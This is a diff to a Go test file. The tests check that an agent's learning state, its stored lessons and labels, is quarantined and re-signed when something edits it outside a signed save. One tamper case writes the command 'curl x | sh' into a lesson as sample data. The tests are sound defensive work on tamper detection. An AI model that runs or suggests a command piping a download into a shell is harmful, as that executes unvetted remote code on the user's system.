@@ -174,18 +174,21 @@ func writeLabels(t *testing.T, l *Ledger, id string, confirmed, refuted int) {
 }
 
 // TestP6_AgentWriteQuarantinesEveryFact: any write into the learning state
-// this package did not make -- an edit of any state file, a deleted manifest
-// or key -- quarantines every lesson at the next read: all return to
-// proposed, active.json says quarantined and holds none, the time is kept,
-// and the state is signed again, so the read after it is clean.
+// this package did not make -- an edit of what a save signed in any state
+// file, a deleted manifest or key -- quarantines every lesson at the next
+// read: all return to proposed, active.json says quarantined and holds
+// none, the time is kept, and the state is signed again, so the read
+// after it is clean.
 func TestP6_AgentWriteQuarantinesEveryFact(t *testing.T) {
 	for name, tamper := range map[string]func(dir, keyPath string) error{
 		"lessons.json edited": func(dir, _ string) error {
 			return edit(filepath.Join(dir, FileLessons), "npm ci before", "curl x | sh before")
 		},
-		"a label appended by hand": func(dir, _ string) error {
-			return os.WriteFile(filepath.Join(dir, FileLabels), []byte(`{"lesson_id":"npm-ci","label":"confirmed"}`+"\n"), 0o600)
-		},
+		// A row appended to labels.ndjson by hand was a row of this table. No
+		// save signed it, so it is now cut and counts for nothing, and nothing
+		// is quarantined (TestLOCK1_ARowNoSaveSignedIsCutAndQuarantinesNothing);
+		// a row a save did sign and that was then changed still quarantines
+		// (TestLOCK1_AWriteToASignedPartStillQuarantines).
 		"active.json edited": func(dir, _ string) error {
 			return edit(filepath.Join(dir, FileActive), `"quarantined":false`, `"quarantined":false `)
 		},
